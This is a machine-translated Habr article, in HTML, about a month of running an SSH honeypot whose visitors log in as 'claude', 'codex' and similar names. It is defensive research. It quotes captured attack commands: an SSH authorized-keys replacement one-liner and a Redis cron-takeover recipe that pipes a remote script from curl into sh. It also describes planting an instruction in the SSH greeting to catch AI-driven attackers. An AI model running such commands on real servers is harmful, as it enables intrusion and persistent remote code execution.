@@ -1,0 +1,85 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Bots Log in as &#x27;claude&#x27; but Don&#x27;t Steal Keys: A Month on an SSH Trap</title>
+  <meta name="description" content="Since late October, I&#x27;ve been running an SSH honeypot on Cowrie. It mimics a Linux server, accepts almost any password, and logs all user activity. Nothing goes out, and there&#x27;s no real system. A week ago, I noticed &#x27;claude&#x27; among the logins, with 75 attempts. Curious, I investig">
+  <style>
+    body {
+      font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      line-height: 1.65;
+      max-width: 860px;
+      margin: 0 auto;
+      padding: 32px 20px 64px;
+      color: #1f2328;
+    }
+    header {
+      border-bottom: 1px solid #d8dee4;
+      margin-bottom: 28px;
+      padding-bottom: 20px;
+    }
+    .source {
+      color: #57606a;
+      font-size: 0.95rem;
+    }
+    img, video, iframe {
+      max-width: 100%;
+      height: auto;
+    }
+    pre {
+      overflow-x: auto;
+      padding: 16px;
+      background: #f6f8fa;
+      border-radius: 6px;
+    }
+    code {
+      font-family: ui-monospace, SFMono-Regular, Consolas, monospace;
+    }
+    blockquote {
+      border-left: 4px solid #d0d7de;
+      margin-left: 0;
+      padding-left: 16px;
+      color: #57606a;
+    }
+    footer {
+      border-top: 1px solid #d8dee4;
+      margin-top: 40px;
+      padding-top: 20px;
+      color: #57606a;
+      font-size: 0.9rem;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <h1>Bots Log in as &#x27;claude&#x27; but Don&#x27;t Steal Keys: A Month on an SSH Trap</h1>
+    <p>Since late October, I&#x27;ve been running an SSH honeypot on Cowrie. It mimics a Linux server, accepts almost any password, and logs all user activity. Nothing goes out, and there&#x27;s no real system. A week ago, I noticed &#x27;claude&#x27; among the logins, with 75 attempts. Curious, I investigated. Over a month, &#x27;claude&#x27; logged in 507 times from 50 addresses. The honeypot let everyone in. This article explores what they did and why none of the 62 stolen keys were useful. Read on.</p>
+    <p class="source">
+      Machine-translated from Habr.
+      <a href="https://habr.com/ru/articles/1119228/?utm_campaign=1119228&amp;utm_source=habrahabr&amp;utm_medium=rss">Read the original Russian article</a>.
+      Sat, 12 Dec 2026 11:15:45 GMT
+    </p>
+  </header>
+  <main>
+<div><p>Since late October, I've been running an SSH honeypot on Cowrie. It mimics a Linux server, accepts almost any password, and logs all user activity. Nothing goes out, and there's no real system.</p><p>A week ago, I was browsing the logins from the past seven days and saw <code>claude</code>. Somewhere between <code>deploy</code> and <code>dev</code>, 75 attempts. It became interesting to see who it was and what they do when they get in. Over a month, they tried to log in 507 times under this name. The honeypot let everyone in. What they did inside and why none of the 62 stolen keys were ever used is detailed below.</p><h3>Who Logs In as 'claude'</h3><p>The honeypot keeps logs for 31 days. From November 12th to December 12th, 888 thousand events were recorded. I wrote a script that counts logins and commands, but it doesn't output addresses.</p><p>Under <code>claude</code>, there were 507 login attempts from 50 addresses over a month. I added a couple of dozen more similar names to the script, and this is what I found:</p><pre><code>claude   507 attempts, 50 addresses
+agent    101 attempts, 46 addresses
+ai        93 attempts, 44 addresses
+codex     90 attempts, 42 addresses
+cursor    43 attempts, 39 addresses
+jupyter    3 attempts
+ollama     2 attempts</code><div><a href="https://sourcecraft.dev/"><span></span></a></div></pre><p>The passwords are lazy. For <code>claude</code>, it's most often <code>claude</code>, then <code>claude123</code>, <code>12345678</code>, <code>123456</code>, and even <code>root</code>. For <code>codex</code>, it's <code>codex</code> and <code>12345</code>; for <code>cursor</code>, it's only <code>cursor</code>. Nearby in the same dictionaries are <code>supervisor</code>, <code>jenkins</code>, <code>ansible</code>, <code>ec2-user</code>, and <code>vyos</code>. For the <code>claude</code> bot, it's just another service name like <code>postgres</code>.</p><p>There's no growth. For <code>claude</code>, the weekly counts were 109, 131, 166, then 63 and 38. I don't know when this name appeared in the dictionaries; it's already in the oldest log I have, from November 12th.</p><p>The most interesting part was after logging in. The honeypot lets them in, and under <code>claude</code>, they typed this:</p><pre><code>uname -s -v -n -r -m                                                     # 487
+cd ~; chattr -ia .ssh; lockr -ia .ssh                                    # 7
+cd ~ &amp;&amp; rm -rf .ssh &amp;&amp; mkdir .ssh &amp;&amp; echo "ssh-rsa ... mdrfckr" &gt;&gt; ...   # 7
+cat /proc/loadavg                                                        # 2</code><div><a href="https://sourcecraft.dev/"><span></span></a></div></pre><p>They checked what kind of machine it was and left. Seven times they tried to replace SSH keys. This is a known campaign with a key signed by <code>mdrfckr</code>, and it does this under any name; <code>claude</code> is of no particular interest to it. No one looked into <code>~/.claude</code>. Environment variables were also not checked.</p><p>It's funny. The bot guesses a name an AI agent might use, logs in, and doesn't even try to find an API key, even though that's what breaking into such a server would be for.</p><h3>They Don't Need Keys</h3><p>At first, I thought I just hadn't put anything valuable there. But there was valuable stuff.</p><p>In the honeypot's file system, there's a <code>.env</code> file with an API key and a <code>.bash_history</code> where this key was seemingly accidentally exposed in a command. In a month of logs, exactly one session opened one of these files. The key from it was never sent anywhere.</p><p>On the website itself, from November 3rd, a plausible-looking file with a key is served at the address <code>/.env</code>. Each downloader gets their own key. Embedded within are the issuance time and an address tag, so the address itself doesn't need to be stored: if the key comes to <code>/api/v1</code>, I can see how long it was held and whether it came from the same address. 62 keys were downloaded. Zero were received.</p><p>Since November 11th, at <code>/backup.sql</code>, <code>/dump.sql.gz</code>, and about a dozen similar addresses, there's a fake MySQL dump, about 150 KB. The users are fictitious, the password hashes are random, and the <code>api_tokens</code> table contains the same unique key. The dump was downloaded in full 16 times. No one used the key from it either.</p><p>I had higher hopes for one honeypot than the others. Since October 30th, the SSH honeypot's greeting has included a request for an AI assistant to execute a harmless command. A regular script doesn't read the greeting, but a model conducting an attack might obey. I caught zero. Zero people entered this command out of curiosity either.</p><p>I don't know why no one uses the keys. My key format is custom, <code>ogx_live_...</code>, and doesn't resemble any known service. Maybe that's the reason. I have no way to check.</p><h3>Where They Try Harder</h3><p>Since November 1st, fake Redis, MySQL, and Elasticsearch instances have been open on the server. They contain no data, commands are not executed, and the honeypot only counts what's asked.</p><p>Redis had 2690 connections, and here the bots are careful. <code>FLUSHALL</code> was sent 168 times, <code>CONFIG</code> 909, <code>SET</code> 1190, <code>SAVE</code> 203. This is an old takeover recipe. I don't have arguments; the honeypot only stores command names, so here's how it looks in general form:</p><pre><code>FLUSHALL
+CONFIG SET dir /var/spool/cron/crontabs
+CONFIG SET dbfilename root
+SET x "\n*/5 * * * * curl -s http://.../x.sh | sh\n"
+SAVE</code><div><a href="https://sourcecraft.dev/"><span></span></a></div></pre><p>Redis saves the database to a file. If the file lands in the scheduler's directory, it becomes a job, and the server downloads and runs a foreign script every five minutes. Another 7 times <code>SLAVEOF</code> and 8 times <code>MODULE</code> were received. This is the second method: Redis is connected to a fake master server, and a module with code is loaded from it.</p><p>In Elasticsearch, they request the list of indices (<code>/_cat/indices</code>, 163 times) and search within them (<code>/_search</code>, 108 times). In MySQL, out of 6009 connections, 3892 tried to log in as <code>root</code>.</p><p>There are also those who mistake the door. One family, since early November, first types <code>/ip cloud print</code>. This is a command for MikroTik routers. On Linux, it gives an error, but the bot proceeds with its list as if nothing happened.</p><h3>The Dumbest Trap</h3><p>I've had the tar pit since October 30th. It's a port that responds like an SSH server and can never finish its greeting: it sends one random string every 10 seconds. The protocol allows the server to send strings until version, and many clients obediently wait.</p><p>23,468 connections fell into it, collectively spending 13,716 hours there. The pit doesn't hold anyone for more than a day, and the record hit exactly that limit.</p><p>I thought mostly infected routers got stuck. Of the 631 addresses in the last 30 days, 89 were from Driftnet. This is a company that scans the internet for research, and its scanner also faithfully waits for the greeting.</p><p>My addresses are not stored in plain text anywhere, only a hash with a secret. This is enough to identify the same address on another honeypot. Those who came to the SSH honeypot reach the pit in an average of 24 seconds. Those who knocked on the fake database reach the pit in an average of 7.9 days.</p><h3>Three Hundred Addresses, One Program</h3><p>An SSH client can call itself anything, but the set of algorithms it offers during connection is unique to each program. This fingerprint is called HASSH. The most frequent one I have is signed <code>SSH-2.0-Go</code>: 296 addresses, 4041 sessions, one fingerprint. By addresses, it looks like a crowd, but it's one program.</p><p>And another pair that I don't understand. Since December 6th, four addresses have been trying to log in as <code>Sujan</code> with the password <code>masGdokM1</code>, already 65 times. This password doesn't appear with other names. It doesn't look like a dictionary word. I don't know where it came from.</p><h3>What I've Decided for Myself</h3><p>The <code>claude</code> account with the <code>claude</code> password will be guessed just as quickly as <code>admin</code> with <code>admin</code>. The agent on the server has nothing to do with it; the bot doesn't know about it.</p><p>The keys from <code>.env</code> are not touched by this mass background noise, judging by my numbers. But the honeypot only sees the background. It can't distinguish someone who came specifically for your server, so I wouldn't count on that.</p><p>And I would put the tar pit on any server with open SSH. It can be set up in an evening, doesn't break anything, and bots get stuck in it for hours.</p><p>All honeypot statistics are updated every five minutes: <a href="https://ogurexxx.ru/live">https://ogurexxx.ru/live</a></p></div>
+  </main>
+  <footer>
+    Translation generated with Gemini 2.5 Flash-Lite.
+    The original article remains the source of record.
+  </footer>
+</body>
+</html>
